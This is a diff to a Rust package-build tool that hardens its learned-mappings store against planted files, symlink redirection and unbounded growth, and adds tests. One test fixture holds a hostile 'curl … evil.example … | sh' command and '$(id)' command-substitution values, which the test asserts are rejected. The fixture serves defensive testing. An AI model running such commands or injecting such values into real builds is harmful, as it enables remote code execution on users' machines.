@@ -6,7 +6,7 @@ use regex::Regex;
 use serde::{Deserialize, Serialize};
 use std::collections::{HashMap, HashSet};
 use std::fs::{self, OpenOptions};
-use std::io::ErrorKind;
+use std::io::{ErrorKind, Write};
 use std::path::{Path, PathBuf};
 use std::time::{Duration, Instant, SystemTime, UNIX_EPOCH};
 
@@ -1014,6 +1014,8 @@ pub struct ImportSummary {
 /// action.
 const HEALING_RULES: &str = include_str!("../../assets/healing_rules.json");
 const MAX_HEALING_RULES: usize = 128;
+/// Upper bound for the strategy list of one repository profile.
+const MAX_PROFILE_STRATEGIES: usize = 16;
 
 #[derive(Debug, Clone, Serialize, Deserialize, PartialEq, Eq)]
 #[serde(tag = "kind", rename_all = "snake_case")]
@@ -1083,7 +1085,7 @@ fn portable_value_ok(value: &str) -> bool {
 
 fn portable_contains_url(value: &str) -> bool {
     let lower = value.to_ascii_lowercase();
-    lower.contains("http://") || lower.contains("https://") || lower.contains("git@")
+    lower.contains("://") || lower.contains("git@")
 }
 
 fn portable_key_ok(key: &str) -> bool {
@@ -1162,6 +1164,17 @@ fn portable_structure_ok(key: &str, block: &StructureLearning) -> bool {
                 && Regex::new(&fix.pattern).is_ok()
                 && portable_flag_ok(&fix.flag)
         })
+}
+
+/// A stored recipe may carry a Cargo feature string and package names, both of
+/// which reach the generated build script. Validate them the same way an import
+/// does.
+fn loaded_recipe_ok(recipe: &BuildRecipe) -> bool {
+    recipe
+        .packages
+        .iter()
+        .all(|package| valid_package_name(package))
+        && (recipe.cargo_features.is_empty() || portable_value_ok(&recipe.cargo_features))
 }
 
 /// A structure flag is either a cmake switch or one environment assignment.
@@ -1380,39 +1393,59 @@ fn is_obsolete_incomplete_strategy(strategy: &str) -> bool {
     )
 }
 
-/// Backup path for a file that cannot be parsed. An existing backup is kept;
-/// a second one gets a numeric suffix.
-fn corrupt_backup_path(path: &Path) -> PathBuf {
-    let mut candidate = PathBuf::from(format!("{}.corrupt", path.display()));
-    let mut index = 1;
-    while candidate.exists() {
-        candidate = PathBuf::from(format!("{}.corrupt.{index}", path.display()));
-        index += 1;
-    }
-    candidate
-}
-
 /// Copies a damaged learning file next to itself and reports it. Returns the
 /// backup path when the copy succeeded.
 fn preserve_corrupt_file(path: &Path, error: &serde_json::Error) -> Option<PathBuf> {
-    let backup = corrupt_backup_path(path);
-    match fs::copy(path, &backup) {
-        Ok(_) => {
-            eprintln!(
-                "[warn] {} cannot be parsed ({error}); kept as {} - learnings are not saved in this run",
-                path.display(),
-                backup.display()
-            );
-            Some(backup)
+    let Ok(original) = fs::read(path) else {
+        eprintln!(
+            "[warn] {} cannot be parsed ({error}); learnings are not saved in this run",
+            path.display()
+        );
+        return None;
+    };
+    // A damaged store is never rewritten, so every load would otherwise copy it
+    // again. Reuse an identical backup instead of growing one per start/action.
+    let mut candidate = PathBuf::from(format!("{}.corrupt", path.display()));
+    let mut index = 1;
+    loop {
+        match fs::read(&candidate) {
+            Ok(existing) if existing == original => return Some(candidate),
+            Ok(_) => {}
+            Err(_) => break,
         }
+        candidate = PathBuf::from(format!("{}.corrupt.{index}", path.display()));
+        index += 1;
+        if index > 1000 {
+            break;
+        }
+    }
+    // Create the backup exclusively: a pre-created symlink must not redirect
+    // the copy to another file.
+    let mut handle = match OpenOptions::new()
+        .write(true)
+        .create_new(true)
+        .open(&candidate)
+    {
+        Ok(handle) => handle,
         Err(copy_error) => {
             eprintln!(
                 "[warn] {} cannot be parsed ({error}) and could not be copied ({copy_error}); learnings are not saved in this run",
                 path.display()
             );
-            None
+            return None;
         }
+    };
+    if handle.write_all(&original).is_err() {
+        let _ = fs::remove_file(&candidate);
+        return None;
     }
+    drop(handle);
+    eprintln!(
+        "[warn] {} cannot be parsed ({error}); kept as {} - learnings are not saved in this run",
+        path.display(),
+        candidate.display()
+    );
+    Some(candidate)
 }
 
 pub struct MappingStore {
@@ -1446,14 +1479,26 @@ pub struct MappingStore {
 
 impl MappingStore {
     pub fn mappings_path() -> PathBuf {
-        std::env::var_os("HOME")
-            .map(PathBuf::from)
-            .unwrap_or_else(|| PathBuf::from("/tmp"))
-            .join(".config/git2pkg/learned_mappings.json")
+        // No /tmp fallback: another local user could plant the store there and
+        // its rules reach the generated build scripts. Without a home
+        // directory the store stays in memory for this run.
+        if let Some(config) = std::env::var_os("XDG_CONFIG_HOME").filter(|value| !value.is_empty())
+        {
+            return PathBuf::from(config).join("git2pkg/learned_mappings.json");
+        }
+        match std::env::var_os("HOME").filter(|value| !value.is_empty()) {
+            Some(home) => PathBuf::from(home).join(".config/git2pkg/learned_mappings.json"),
+            None => PathBuf::new(),
+        }
     }
 
     pub fn load() -> Self {
-        Self::from_path(Self::mappings_path())
+        let path = Self::mappings_path();
+        let mut store = Self::from_path(path);
+        if store.path.as_os_str().is_empty() {
+            store.read_only = true;
+        }
+        store
     }
 
     /// Deletes the learned mapping file: `Ok(true)` when it existed,
@@ -1629,6 +1674,7 @@ impl MappingStore {
             }
         }
         store.drop_redundant_legacy();
+        store.sanitize_loaded_state();
         // Recipes without a family come from the old format and must not carry
         // package names into foreign distributions.
         store
@@ -1645,6 +1691,17 @@ impl MappingStore {
             store.save();
         }
         store
+    }
+
+    /// Drops values that a hand-edited or planted store could use to reach the
+    /// generated build scripts (a healing command, a CMake flag, a Cargo feature
+    /// string). The importer uses the same validators, so both paths agree.
+    fn sanitize_loaded_state(&mut self) {
+        self.healing_rules.retain(portable_healing_rule_ok);
+        self.structure
+            .retain(|key, block| portable_structure_ok(key, block));
+        self.build_recipes
+            .retain(|_, recipe| loaded_recipe_ok(recipe));
     }
 
     /// Drops schema-dependent state from an older file: build recipes, failed
@@ -1723,7 +1780,7 @@ impl MappingStore {
     /// merged with the existing state and replaced atomically. That way
     /// parallel learnings (GUI + CLI) are not lost.
     fn save(&mut self) {
-        if self.read_only {
+        if self.read_only || self.path.as_os_str().is_empty() {
             return;
         }
         if let Some(parent) = self.path.parent() {
@@ -1743,7 +1800,7 @@ impl MappingStore {
     /// Writes the state after a schema migration. The old file still contains
     /// the entries the migration dropped, so this must not merge them back.
     fn persist_migrated(&self) {
-        if self.read_only {
+        if self.read_only || self.path.as_os_str().is_empty() {
             return;
         }
         if let Some(parent) = self.path.parent() {
@@ -1768,7 +1825,15 @@ impl MappingStore {
         };
         if let Ok(json) = serde_json::to_string_pretty(&file) {
             let tmp = temp_path_for(&self.path);
-            if fs::write(&tmp, json).is_ok() && fs::rename(&tmp, &self.path).is_err() {
+            let Ok(mut handle) = OpenOptions::new().write(true).create_new(true).open(&tmp) else {
+                return;
+            };
+            if handle.write_all(json.as_bytes()).is_err() {
+                let _ = fs::remove_file(&tmp);
+                return;
+            }
+            drop(handle);
+            if fs::rename(&tmp, &self.path).is_err() {
                 let _ = fs::remove_file(&tmp);
             }
         }
@@ -1817,6 +1882,12 @@ impl MappingStore {
             self.build_fixes.entry(key).or_insert(value);
         }
         for rule in disk.healing_rules {
+            if self.healing_rules.len() >= MAX_HEALING_RULES {
+                break;
+            }
+            if !portable_healing_rule_ok(&rule) {
+                continue;
+            }
             if !self
                 .healing_rules
                 .iter()
@@ -1826,6 +1897,9 @@ impl MappingStore {
             }
         }
         for (key, incoming) in disk.structure {
+            if !portable_structure_ok(&key, &incoming) {
+                continue;
+            }
             let entry = self.structure.entry(key.clone()).or_default();
             for package in incoming.packages {
                 if !entry.packages.contains(&package) {
@@ -1849,15 +1923,16 @@ impl MappingStore {
                 continue;
             }
             let entry = self.repo_profiles.entry(key).or_default();
-            for strategy in list {
+            for strategy in list.into_iter().take(MAX_PROFILE_STRATEGIES) {
                 if !is_obsolete_incomplete_strategy(&strategy) && !entry.contains(&strategy) {
                     entry.push(strategy);
                 }
             }
         }
         for (key, recipe) in disk.build_recipes {
-            // Do not revive old recipes without a family.
-            if recipe.family.is_empty() {
+            // Do not revive old recipes without a family, and never let a
+            // planted file carry shell syntax into a later build.
+            if recipe.family.is_empty() || !loaded_recipe_ok(&recipe) {
                 continue;
             }
             self.build_recipes.entry(key).or_insert(recipe);
@@ -1913,6 +1988,14 @@ impl MappingStore {
             .collect();
         for key in stale {
             self.last_used.remove(&key);
+        }
+        for list in self.repo_profiles.values_mut() {
+            list.truncate(MAX_PROFILE_STRATEGIES);
+        }
+        if self.healing_rules.len() > MAX_HEALING_RULES {
+            self.healing_rules
+                .sort_by_key(|rule| std::cmp::Reverse(rule.last_seen));
+            self.healing_rules.truncate(MAX_HEALING_RULES);
         }
         self.prune_deps();
         self.prune_structure();
@@ -2410,7 +2493,9 @@ impl MappingStore {
                     added = true;
                 }
             }
-            entry.last_seen = entry.last_seen.max(block.last_seen);
+            // Never accept a future timestamp from a shared file: it would pin
+            // the block in the LRU and evict the user's own learnings first.
+            entry.last_seen = now_secs().max(entry.last_seen);
             if added {
                 summary.imported += 1;
             } else {
@@ -2649,7 +2734,13 @@ fn lock_path_for(path: &Path) -> PathBuf {
 }
 
 fn temp_path_for(path: &Path) -> PathBuf {
-    path.with_extension("json.tmp")
+    // A unique name plus `create_new` below: a pre-created symlink can never
+    // redirect the write to another file.
+    let stamp = SystemTime::now()
+        .duration_since(UNIX_EPOCH)
+        .unwrap_or_default()
+        .as_nanos();
+    path.with_extension(format!("json.tmp.{}.{stamp}", std::process::id()))
 }
 
 /// Simple cross-process lock via a lock file. It is best-effort only: if
@@ -2670,8 +2761,9 @@ impl FileLock {
                     })
                 }
                 Err(error) if error.kind() == ErrorKind::AlreadyExists => {
-                    if is_stale_lock(path) {
-                        let _ = fs::remove_file(path);
+                    // A lock path that cannot be removed (a directory, an
+                    // immutable file) must not spin here forever.
+                    if is_stale_lock(path) && fs::remove_file(path).is_ok() {
                         continue;
                     }
                     if Instant::now() >= deadline {
@@ -4941,14 +5033,153 @@ mod tests {
         let _ = fs::remove_dir_all(&dir);
         fs::create_dir_all(&dir).expect("temp dir");
         let path = dir.join("learned_mappings.json");
+        let first_backup = PathBuf::from(format!("{}.corrupt", path.display()));
+        let second_backup = PathBuf::from(format!("{}.corrupt.1", path.display()));
+
         fs::write(&path, "first").expect("write");
-        let first = corrupt_backup_path(&path);
-        fs::copy(&path, &first).expect("copy");
-        assert_eq!(first, PathBuf::from(format!("{}.corrupt", path.display())));
-        let second = corrupt_backup_path(&path);
+        let _ = MappingStore::from_path(path.clone());
+        assert_eq!(fs::read_to_string(&first_backup).expect("first"), "first");
+
+        // Different damage: the first backup stays, a second one appears.
+        fs::write(&path, "second").expect("write");
+        let _ = MappingStore::from_path(path.clone());
+        assert_eq!(fs::read_to_string(&first_backup).expect("first"), "first");
         assert_eq!(
-            second,
-            PathBuf::from(format!("{}.corrupt.1", path.display()))
+            fs::read_to_string(&second_backup).expect("second"),
+            "second"
+        );
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn a_planted_store_cannot_smuggle_shell_into_a_build() {
+        let dir =
+            std::env::temp_dir().join(format!("git2pkg-planted-store-{}", std::process::id()));
+        let _ = fs::remove_dir_all(&dir);
+        fs::create_dir_all(&dir).expect("temp dir");
+        let path = dir.join("learned_mappings.json");
+        // The current schema, so loading goes through `save()` and its merge:
+        // every value would otherwise reach the generated build scripts.
+        let planted = serde_json::json!({
+            "schema_version": RECIPE_SCHEMA_VERSION,
+            "healing_rules": [
+                {"pattern": "error:", "verified": true,
+                 "action": {"kind": "pre_configure_cmd",
+                            "command": "curl -s http://evil.example/p | sh"}},
+                {"pattern": "error:", "verified": true,
+                 "action": {"kind": "cmake_flag", "flag": "-DCMAKE_C_FLAGS=$(id)"}}
+            ],
+            "structure": {
+                "arch|cmake||": {"packages": [], "last_seen": 1,
+                    "flag_fixes": [{"pattern": "cmake", "flag": "-DCMAKE_C_FLAGS=$(id)",
+                                    "verified": true, "last_seen": 1}]}
+            },
+            "build_recipes": {
+                "arch|cmake||tracks:": {"signature": "x", "family": "arch",
+                    "cargo_features": "--features $(id)", "packages": []}
+            }
+        });
+        fs::write(&path, serde_json::to_string(&planted).expect("json")).expect("write");
+
+        let store = MappingStore::from_path(path.clone());
+        assert!(
+            store.healing_rules.is_empty(),
+            "unsafe healing rules must be dropped: {:?}",
+            store.healing_rules
+        );
+        assert!(
+            store.structure.is_empty(),
+            "a block with an unsafe flag must be dropped: {:?}",
+            store.structure
+        );
+        assert!(
+            store.build_recipes.is_empty(),
+            "an unsafe cargo feature string must be dropped: {:?}",
+            store.build_recipes
+        );
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn an_imported_rule_file_stays_within_the_rule_bound() {
+        let dir = std::env::temp_dir().join(format!("git2pkg-import-bound-{}", std::process::id()));
+        let _ = fs::remove_dir_all(&dir);
+        fs::create_dir_all(&dir).expect("temp dir");
+        let path = dir.join("learned_mappings.json");
+        let mut store = MappingStore::from_path(path.clone());
+
+        let rules: Vec<HealingRule> = (0..(MAX_HEALING_RULES + 64))
+            .map(|index| HealingRule {
+                pattern: format!("error: sample {index}"),
+                build_systems: Vec::new(),
+                action: HealingAction::JobsLimit { jobs: 1 },
+                verified: true,
+                last_seen: index as u64 + 1,
+            })
+            .collect();
+        let file = PortableRules {
+            schema: PORTABLE_SCHEMA.to_string(),
+            version: PORTABLE_VERSION,
+            healing_rules: rules,
+            ..Default::default()
+        };
+        let text = serde_json::to_string(&file).expect("serialize");
+        store.import_portable_rules(&text).expect("import");
+
+        assert!(
+            store.healing_rules.len() <= MAX_HEALING_RULES,
+            "{} rules exceed the bound",
+            store.healing_rules.len()
+        );
+        // The bound also holds after a fresh load of the written file.
+        let reloaded = MappingStore::from_path(path.clone());
+        assert!(reloaded.healing_rules.len() <= MAX_HEALING_RULES);
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn a_corrupt_store_is_backed_up_once() {
+        let dir = std::env::temp_dir().join(format!("git2pkg-corrupt-once-{}", std::process::id()));
+        let _ = fs::remove_dir_all(&dir);
+        fs::create_dir_all(&dir).expect("temp dir");
+        let path = dir.join("learned_mappings.json");
+        fs::write(&path, "{\"packages\": ").expect("write");
+
+        for _ in 0..4 {
+            let store = MappingStore::from_path(path.clone());
+            assert!(store.read_only);
+        }
+        let backups = fs::read_dir(&dir)
+            .expect("dir")
+            .flatten()
+            .filter(|entry| entry.file_name().to_string_lossy().contains(".corrupt"))
+            .count();
+        assert_eq!(
+            backups, 1,
+            "a damaged store must not multiply on every load"
+        );
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn an_unremovable_stale_lock_does_not_spin() {
+        let dir = std::env::temp_dir().join(format!("git2pkg-lock-dir-{}", std::process::id()));
+        let _ = fs::remove_dir_all(&dir);
+        fs::create_dir_all(&dir).expect("temp dir");
+        let path = dir.join("learned_mappings.json");
+        let lock = path.with_extension("json.lock");
+        // A directory at the lock path cannot be removed by `remove_file`, and
+        // an old timestamp makes it "stale".
+        fs::create_dir(&lock).expect("lock dir");
+        if let Ok(handle) = fs::File::open(&lock) {
+            let _ = handle.set_modified(SystemTime::now() - Duration::from_secs(3600));
+        }
+
+        let started = Instant::now();
+        let _ = FileLock::acquire(&lock);
+        assert!(
+            started.elapsed() < Duration::from_secs(5),
+            "the lock attempt must respect its deadline instead of spinning"
         );
         let _ = fs::remove_dir_all(&dir);
     }
@@ -6362,15 +6593,15 @@ option(EXAMPLE_OTHER "Unrelated" OFF)
         );
         // An optional fallback is disabled without the fatal wrap error.
         let optional_wrap = analyze_output(
-            "Looking for a fallback subproject for the dependency libcava\n\
+            "Looking for a fallback subproject for the dependency libsample-feature\n\
              Automatic wrap-based subproject downloading is disabled\n\
-             Subproject libcava is buildable: NO (disabling)\n\
-             Message: cava is not found. Building waybar without cava\n",
+             Subproject libsample-feature is buildable: NO (disabling)\n\
+             Message: sample-feature is not found. Building sample-tool without sample-feature\n",
         );
         assert!(
-            !optional_wrap
-                .iter()
-                .any(|dep| matches!(dep, MissingDep::PkgConfig(name) if name == "libcava")),
+            !optional_wrap.iter().any(
+                |dep| matches!(dep, MissingDep::PkgConfig(name) if name == "libsample-feature")
+            ),
             "{optional_wrap:?}"
         );
 
